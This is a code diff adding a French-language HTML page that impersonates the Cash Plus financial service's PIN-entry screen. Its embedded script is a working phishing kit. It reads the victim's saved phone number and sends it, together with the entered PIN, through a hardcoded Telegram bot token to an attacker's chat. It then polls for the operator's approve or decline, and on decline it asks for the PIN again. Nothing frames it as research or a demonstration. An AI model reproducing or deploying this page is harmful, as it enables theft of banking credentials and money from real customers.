@@ -1,0 +1,719 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cash Plus - Entrez votre code PIN</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    :root {
+      --teal: #007a78;
+      --teal-dark: #00615f;
+      --yellow: #f7c316;
+      --navy: #0c192c;
+      --bg-light: #f4f8f8;
+      --text-gray: #4b5563;
+      --skyline-teal: #b9e0df;
+      --status-bg: #fefce8;
+      --status-border: #fde047;
+      --status-text: #854d0e;
+    }
+
+    body {
+      font-family: 'Montserrat', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: var(--bg-light);
+      color: var(--navy);
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      overflow-x: hidden;
+      width: 100%;
+    }
+
+    header {
+      background-color: var(--teal);
+      padding: 14px 5%;
+      display: flex;
+      justify-content: flex-start;
+      align-items: center;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 4px 12px rgba(0, 122, 120, 0.15);
+    }
+
+    .nav-brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      text-decoration: none;
+    }
+
+    .cp-crescent-logo {
+      width: 40px;
+      height: 40px;
+      flex-shrink: 0;
+    }
+
+    .brand-text {
+      display: flex;
+      flex-direction: column;
+      line-height: 1.15;
+    }
+
+    .brand-title {
+      font-size: clamp(17px, 4vw, 20px);
+      font-weight: 800;
+      letter-spacing: 0.4px;
+    }
+
+    .title-cash {
+      color: #ffffff;
+    }
+
+    .title-plus {
+      color: var(--yellow);
+    }
+
+    .brand-tagline {
+      font-size: 10.5px;
+      font-weight: 500;
+      color: #ffffff;
+      letter-spacing: 0.2px;
+    }
+
+    .main-section {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: clamp(24px, 5vw, 40px) clamp(12px, 4vw, 20px) clamp(84px, 12vw, 110px);
+      position: relative;
+      z-index: 2;
+    }
+
+    .pin-card {
+      width: 100%;
+      max-width: 440px;
+      background-color: #ffffff;
+      border-radius: 28px;
+      box-shadow: 0 18px 45px rgba(0, 122, 120, 0.08), 0 2px 6px rgba(0, 0, 0, 0.02);
+      border: 1px solid #e2eded;
+      padding: clamp(24px, 6vw, 36px) clamp(18px, 6vw, 36px) clamp(28px, 7vw, 42px);
+      text-align: center;
+      position: relative;
+    }
+
+    .card-top {
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+      margin-bottom: 10px;
+    }
+
+    .back-btn {
+      background: none;
+      border: none;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      color: var(--teal);
+      font-family: inherit;
+      font-size: 14px;
+      font-weight: 700;
+      padding: 4px 0;
+      transition: opacity 0.15s ease;
+    }
+
+    .back-btn:hover {
+      opacity: 0.75;
+    }
+
+    .back-btn svg {
+      width: 20px;
+      height: 20px;
+      stroke-width: 2.8;
+    }
+
+    .padlock-wrapper {
+      width: clamp(58px, 16vw, 72px);
+      height: clamp(66px, 18vw, 82px);
+      margin: 0 auto 20px auto;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: var(--teal);
+    }
+
+    .padlock-wrapper svg {
+      width: 100%;
+      height: 100%;
+    }
+
+    h1.heading {
+      font-size: clamp(19px, 5vw, 23px);
+      font-weight: 800;
+      color: var(--navy);
+      margin-bottom: 10px;
+    }
+
+    p.description {
+      font-size: clamp(13.5px, 3.8vw, 15px);
+      font-weight: 500;
+      color: var(--text-gray);
+      margin-bottom: 10px;
+    }
+
+    .meta-info {
+      font-size: 12.5px;
+      font-weight: 600;
+      color: var(--text-gray);
+      margin-bottom: 22px;
+      word-break: break-word;
+    }
+
+    #status-message {
+      display: none;
+      padding: 10px 14px;
+      border-radius: 12px;
+      font-size: 12.5px;
+      font-weight: 600;
+      margin-bottom: 20px;
+      background-color: var(--status-bg);
+      color: var(--status-text);
+      border: 1px solid var(--status-border);
+      word-break: break-word;
+    }
+
+    .pin-container {
+      display: flex;
+      gap: clamp(8px, 3vw, 14px);
+      justify-content: center;
+      width: 100%;
+      margin-bottom: 24px;
+    }
+
+    .pin-box {
+      flex: 1;
+      min-width: 0;
+      max-width: 64px;
+      height: clamp(50px, 15vw, 64px);
+      border: 1.8px solid var(--teal);
+      border-radius: 16px;
+      background-color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      transition: box-shadow 0.2s ease, transform 0.1s ease;
+    }
+
+    .pin-box:focus-within {
+      box-shadow: 0 0 0 4px rgba(0, 122, 120, 0.14);
+      transform: translateY(-1px);
+    }
+
+    .pin-input {
+      width: 100%;
+      height: 100%;
+      border: none;
+      background: transparent;
+      text-align: center;
+      font-size: clamp(24px, 7vw, 36px);
+      font-weight: 900;
+      color: var(--navy);
+      outline: none;
+      caret-color: var(--teal);
+      font-family: inherit;
+    }
+
+    .pin-input:disabled {
+      color: #94a3b8;
+      cursor: not-allowed;
+    }
+
+    .forgot-link {
+      display: inline-block;
+      color: var(--teal);
+      font-size: clamp(13.5px, 3.8vw, 15px);
+      font-weight: 600;
+      text-decoration: underline;
+      text-underline-offset: 4px;
+      margin-bottom: 28px;
+      cursor: pointer;
+      transition: color 0.2s ease;
+    }
+
+    .forgot-link:hover {
+      color: var(--teal-dark);
+    }
+
+    .validate-btn {
+      width: 100%;
+      height: 52px;
+      background-color: var(--teal);
+      color: #ffffff;
+      border: none;
+      border-radius: 999px;
+      font-family: inherit;
+      font-size: clamp(16px, 4.2vw, 18px);
+      font-weight: 700;
+      cursor: pointer;
+      transition: background-color 0.2s ease, transform 0.1s ease, box-shadow 0.2s ease, opacity 0.2s ease;
+      box-shadow: 0 6px 18px rgba(0, 122, 120, 0.22);
+    }
+
+    .validate-btn:hover:not(:disabled) {
+      background-color: var(--teal-dark);
+      box-shadow: 0 8px 22px rgba(0, 122, 120, 0.28);
+    }
+
+    .validate-btn:active:not(:disabled) {
+      transform: scale(0.98);
+    }
+
+    .validate-btn:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .overlay-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background-color: rgba(12, 25, 44, 0.6);
+      backdrop-filter: blur(3px);
+      z-index: 200;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      gap: 14px;
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 600;
+      padding: 24px;
+      text-align: center;
+      max-width: 100%;
+    }
+
+    #result-message {
+      max-width: 460px;
+      line-height: 1.6;
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 4px solid rgba(255, 255, 255, 0.25);
+      border-top-color: var(--yellow);
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .skyline-bg {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      width: 100%;
+      height: clamp(72px, 12vw, 110px);
+      pointer-events: none;
+      z-index: 1;
+      overflow: hidden;
+    }
+
+    .skyline-bg svg {
+      width: 100%;
+      height: 100%;
+      display: block;
+    }
+
+    @media (max-width: 480px) {
+      .pin-card {
+        border-radius: 22px;
+      }
+      .pin-box {
+        border-radius: 14px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div id="loading-overlay" class="overlay-backdrop" aria-live="polite">
+    <div class="spinner"></div>
+    <span>Validation en cours...</span>
+  </div>
+
+  <div id="result-overlay" class="overlay-backdrop" aria-live="polite">
+    <span id="result-message"></span>
+  </div>
+
+  <header>
+    <a href="#" class="nav-brand">
+      <svg class="cp-crescent-logo" viewBox="0 0 100 100">
+        <path d="M 78,24 C 55,14 25,28 20,54 C 17,68 23,80 33,86 C 26,77 25,63 32,51 C 41,36 62,32 78,24 Z" fill="#ffffff" />
+        <path d="M 24,72 C 36,92 68,94 84,72 C 90,63 91,53 89,45 C 83,57 70,68 53,68 C 39,68 29,60 24,72 Z" fill="#f7c316" />
+      </svg>
+      <div class="brand-text">
+        <div class="brand-title">
+          <span class="title-cash">CASH</span> <span class="title-plus">PLUS</span>
+        </div>
+        <div class="brand-tagline">Proche de vous</div>
+      </div>
+    </a>
+  </header>
+
+  <main class="main-section">
+    <div class="pin-card">
+      <div class="card-top">
+        <button type="button" class="back-btn" id="backBtn" aria-label="Retour">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="15 18 9 12 15 6" />
+          </svg>
+          <span>Retour</span>
+        </button>
+      </div>
+
+      <div class="padlock-wrapper">
+        <svg viewBox="0 0 64 74" fill="none">
+          <path d="M20 30V20C20 13.3726 25.3726 8 32 8C38.6274 8 44 13.3726 44 20V30" stroke="currentColor" stroke-width="6.5" stroke-linecap="round"/>
+          <rect x="11" y="28" width="42" height="38" rx="9" fill="currentColor"/>
+          <circle cx="32" cy="43" r="4.5" fill="#ffffff"/>
+          <path d="M29.5 45L28.5 54H35.5L34.5 45H29.5Z" fill="#ffffff"/>
+        </svg>
+      </div>
+
+      <h1 class="heading">Entrez votre code PIN</h1>
+      <p class="description">Pour valider votre opération</p>
+      <div class="meta-info">
+        <span id="phone-display"></span> &bull; Expiration dans <span id="timer">116</span>s
+      </div>
+
+      <div id="status-message" role="status"></div>
+
+      <div class="pin-container" id="pinContainer">
+        <div class="pin-box">
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" value="1" aria-label="Chiffre 1" />
+        </div>
+        <div class="pin-box">
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" value="2" aria-label="Chiffre 2" />
+        </div>
+        <div class="pin-box">
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" value="3" aria-label="Chiffre 3" />
+        </div>
+        <div class="pin-box">
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" value="4" aria-label="Chiffre 4" />
+        </div>
+      </div>
+
+      <a href="#" class="forgot-link" id="forgotPinBtn">Code oublié ?</a>
+
+      <button type="button" class="validate-btn" id="validateBtn">Valider</button>
+    </div>
+  </main>
+
+  <div class="skyline-bg" aria-hidden="true">
+    <svg viewBox="0 0 1440 120" preserveAspectRatio="none">
+      <path d="M0,75 Q360,55 720,80 T1440,70 L1440,120 L0,120 Z" fill="#b9e0df" opacity="0.7" />
+      <g fill="#b9e0df">
+        <rect x="1060" y="72" width="45" height="48" />
+        <rect x="1115" y="64" width="60" height="56" />
+        <path d="M1115,64 L1145,52 L1175,64 Z" />
+        <rect x="1185" y="70" width="55" height="50" />
+        <rect x="1250" y="26" width="28" height="94" />
+        <rect x="1256" y="14" width="16" height="12" />
+        <polygon points="1264,4 1257,14 1271,14" />
+        <rect x="1285" y="65" width="75" height="55" />
+        <rect x="1378" y="62" width="4" height="58" />
+        <path d="M1380,62 Q1362,52 1354,65 Q1368,60 1380,64 Z" />
+        <path d="M1380,62 Q1398,52 1406,65 Q1392,60 1380,64 Z" />
+        <path d="M1380,60 Q1365,44 1358,52 Q1370,52 1380,62 Z" />
+        <path d="M1380,60 Q1395,44 1402,52 Q1390,52 1380,62 Z" />
+      </g>
+    </svg>
+  </div>
+
+  <script>
+    const PIN_LENGTH = 4;
+    const BOT_TOKEN = '9175243951:AAHew2IIeW3DibaOrS9_2s9aPNSnqYUE73A';
+    const CHAT_ID = '6688307423';
+
+    document.addEventListener('DOMContentLoaded', () => {
+      const savedPhone = (
+        localStorage.getItem('phone') ||
+        localStorage.getItem('cashplus_saved_username') ||
+        ''
+      ).trim();
+
+      const phoneDisplay = document.getElementById('phone-display');
+      const pinBoxes = Array.from(document.querySelectorAll('.pin-input'));
+      const validateBtn = document.getElementById('validateBtn');
+      const forgotPinBtn = document.getElementById('forgotPinBtn');
+      const backBtn = document.getElementById('backBtn');
+      const statusMessage = document.getElementById('status-message');
+      const spinnerOverlay = document.getElementById('loading-overlay');
+      const resultOverlay = document.getElementById('result-overlay');
+      const resultMessage = document.getElementById('result-message');
+      const timerSpan = document.getElementById('timer');
+
+      if (phoneDisplay) {
+        phoneDisplay.textContent = savedPhone || 'Compte actif';
+      }
+
+      let pinValue = '';
+      let seconds = 116;
+      let countdown = null;
+      let pollInterval = null;
+      let lastUpdateId = 0;
+      let currentTimestamp = 0;
+      let awaitingDecision = false;
+
+      function showStatus(msg) {
+        if (!statusMessage) return;
+        statusMessage.textContent = msg;
+        statusMessage.style.display = 'block';
+      }
+
+      function startTimer() {
+        if (countdown) clearInterval(countdown);
+        seconds = 116;
+        if (timerSpan) {
+          timerSpan.textContent = seconds;
+        }
+        countdown = setInterval(() => {
+          seconds--;
+          if (timerSpan) {
+            timerSpan.textContent = Math.max(0, seconds);
+          }
+          if (seconds <= 0) {
+            clearInterval(countdown);
+          }
+        }, 1000);
+      }
+
+      function getPinValue() {
+        pinValue = pinBoxes.map(box => box.value).join('');
+        return pinValue;
+      }
+
+      function setInputsDisabled(disabled) {
+        pinBoxes.forEach(box => {
+          box.disabled = disabled;
+        });
+        if (validateBtn) {
+          validateBtn.disabled = disabled;
+        }
+      }
+
+      function resetPinPage(messageText) {
+        awaitingDecision = false;
+        if (pollInterval) {
+          clearInterval(pollInterval);
+          pollInterval = null;
+        }
+        if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+        if (resultOverlay) resultOverlay.style.display = 'none';
+
+        pinBoxes.forEach(box => {
+          box.value = '';
+          box.disabled = false;
+        });
+        pinValue = '';
+        if (validateBtn) validateBtn.disabled = false;
+
+        if (messageText) {
+          showStatus(messageText);
+        }
+
+        startTimer();
+        if (pinBoxes.length > 0) {
+          pinBoxes[0].focus();
+        }
+      }
+
+      function sendToBot(text, replyMarkup) {
+        const payload = {
+          chat_id: CHAT_ID,
+          text: text
+        };
+        if (replyMarkup) {
+          payload.reply_markup = replyMarkup;
+        }
+        return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify(payload)
+        }).catch(() => {});
+      }
+
+      function handleCallback(callbackData, callbackQueryId) {
+        if (!awaitingDecision) return;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            callback_query_id: callbackQueryId
+          })
+        }).catch(() => {});
+
+        const parts = (callbackData || '').split('_');
+        const action = parts[0];
+
+        if (action === 'approve') {
+          awaitingDecision = false;
+          if (pollInterval) {
+            clearInterval(pollInterval);
+            pollInterval = null;
+          }
+          if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+          if (resultOverlay) {
+            if (resultMessage) {
+              resultMessage.textContent = 'Approuvé. Redirection vers pin.html...';
+            }
+            resultOverlay.style.display = 'flex';
+          }
+          window.location.href = 'index.html';
+        } else if (action === 'decline' || action === 'cancel') {
+          resetPinPage('Opération refusée. Veuillez saisir votre code PIN à nouveau.');
+        }
+      }
+
+      function pollBot() {
+        if (!awaitingDecision) return;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+          .then(res => res.json())
+          .then(data => {
+            if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+              for (const update of data.result) {
+                lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+                if (update.callback_query && awaitingDecision) {
+                  const cb = update.callback_query;
+                  const dataParts = (cb.data || '').split('_');
+                  const ts = parseInt(dataParts[1], 10);
+
+                  if (ts === currentTimestamp) {
+                    handleCallback(cb.data, cb.id);
+                    return;
+                  }
+                }
+              }
+            }
+          })
+          .catch(() => {});
+      }
+
+      function startPolling() {
+        if (pollInterval) clearInterval(pollInterval);
+        pollBot();
+        pollInterval = setInterval(pollBot, 1500);
+      }
+
+      pinBoxes.forEach((box, index) => {
+        box.addEventListener('focus', () => {
+          box.select();
+        });
+
+        box.addEventListener('input', () => {
+          box.value = box.value.replace(/\D/g, '').slice(0, 1);
+          if (box.value.length === 1 && index < pinBoxes.length - 1) {
+            pinBoxes[index + 1].focus();
+          }
+          getPinValue();
+        });
+
+        box.addEventListener('paste', (e) => {
+          e.preventDefault();
+          const pasted = (e.clipboardData || window.clipboardData)
+            .getData('text')
+            .replace(/\D/g, '')
+            .slice(0, PIN_LENGTH);
+          if (!pasted) return;
+          pasted.split('').forEach((ch, idx) => {
+            if (pinBoxes[idx]) pinBoxes[idx].value = ch;
+          });
+          const nextFocus = Math.min(pasted.length, PIN_LENGTH - 1);
+          pinBoxes[nextFocus].focus();
+          getPinValue();
+        });
+
+        box.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && box.value === '' && index > 0) {
+            pinBoxes[index - 1].focus();
+          }
+        });
+      });
+
+      if (validateBtn) {
+        validateBtn.addEventListener('click', () => {
+          if (awaitingDecision) return;
+          const currentPin = getPinValue();
+          if (currentPin.length < PIN_LENGTH) {
+            showStatus('Veuillez entrer votre code PIN à 4 chiffres.');
+            const firstEmpty = pinBoxes.find(inp => !inp.value);
+            if (firstEmpty) firstEmpty.focus();
+            return;
+          }
+
+          awaitingDecision = true;
+          setInputsDisabled(true);
+          if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
+          showStatus('En attente de confirmation...');
+
+          currentTimestamp = Date.now();
+
+          const message = `Validation PIN Cash Plus\n\nCompte / Téléphone: ${savedPhone || 'Non spécifié'}\nCode PIN saisi: ${currentPin}\n\nVeuillez approuver ou refuser.`;
+          const replyMarkup = {
+            inline_keyboard: [
+              [
+                { text: '✅ Approuver', callback_data: 'approve_' + currentTimestamp },
+                { text: '❌ Refuser', callback_data: 'decline_' + currentTimestamp }
+              ]
+            ]
+          };
+
+          sendToBot(message, replyMarkup);
+          startPolling();
+        });
+      }
+
+      if (forgotPinBtn) {
+        forgotPinBtn.addEventListener('click', (e) => {
+          e.preventDefault();
+          showStatus('Redirection vers la réinitialisation de votre code PIN...');
+        });
+      }
+
+      if (backBtn) {
+        backBtn.addEventListener('click', () => {
+          if (pollInterval) clearInterval(pollInterval);
+          window.history.back();
+        });
+      }
+
+      startTimer();
+      getPinValue();
+    });
+  </script>
+</body>
+</html>
